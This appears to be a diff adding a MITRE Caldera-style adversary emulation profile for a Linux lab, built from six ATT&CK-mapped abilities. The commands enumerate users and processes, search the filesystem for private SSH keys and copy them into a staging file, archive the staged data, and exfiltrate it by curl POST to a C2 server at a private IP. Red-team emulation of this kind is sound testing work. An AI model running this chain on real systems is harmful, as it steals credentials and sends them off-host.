@@ -1,0 +1,72 @@
+id: e5de9655-a085-4158-b73f-db0920918f65
+name: Lab simulation - Linux
+description: ---
+objective: 495a9828-cab1-44dd-a0ca-66e58177d8cc
+atomic_ordering:
+- 5210001012f5f0df001269627b4737e9
+- 4449befa-748a-4b9c-a96d-f191fde47d89
+- 5f15605af1c5d84456f2597e177d8206
+- 99949c34320fef8a7be761003432f1cb
+- b30rtac0c92e77845da477f44a4d1944
+- a64bb1c6-3b97-4cc9-a51b-696920ec2195
+abilities:
+ 5210001012f5f0df001269627b4737e9:
+  name:  Lab - System Owner/User Discovery
+  tactic:  discovery
+  technique_name:  "System Owner/User Discovery"
+  technique_id:  T1033
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       users; w; who
+ 4449befa-748a-4b9c-a96d-f191fde47d89:
+  name:  Lab - Create staging directory
+  tactic:  collection
+  technique_name:  "Data Staged: Local Data Staging"
+  technique_id:  T1074.001
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       mkdir -p /tmp/staged && echo /tmp/staged
+ 5f15605af1c5d84456f2597e177d8206:
+  name:  Lab - Process Discovery - ps
+  tactic:  discovery
+  technique_name:  "Process Discovery"
+  technique_id:  T1057
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       ps >> /tmp/staged/loot.txt; ps aux >> /tmp/staged/loot.txt
+ 99949c34320fef8a7be761003432f1cb:
+  name:  Lab - Discover Private SSH Keys
+  tactic:  credential-access
+  technique_name:  "Unsecured Credentials: Private Keys"
+  technique_id:  T1552.004
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       find / -name "id_rsa" -type f -exec sh -c 'echo "=== $1 ===" >> /tmp/staged/creds.txt; cat "$1" >> /tmp/staged/creds.txt' _ {} \; 2>/dev/null; exit 0
+ b30rtac0c92e77845da477f44a4d1944:
+  name:  Lab - Data Compressed - nix - tar Folder or File
+  tactic:  collection
+  technique_name:  "Archive Collected Data: Archive via Utility"
+  technique_id:  T1560.001
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       tar -cvzf /tmp/staged_data.tar.gz /tmp/staged
+ a64bb1c6-3b97-4cc9-a51b-696920ec2195:
+  name:  Lab - Exfiltration to C2
+  tactic:  exfiltration
+  technique_name:  "Exfiltration Over Alternative Protocol"
+  technique_id:  T1048
+  executors: 
+   - sh:
+     platform: linux
+     command: |
+       curl -k -X POST -H "X-Request-Id: $(hostname)-#{paw}" -F "data=@/tmp/staged_data.tar.gz" https://10.72.0.11:8889/file/upload
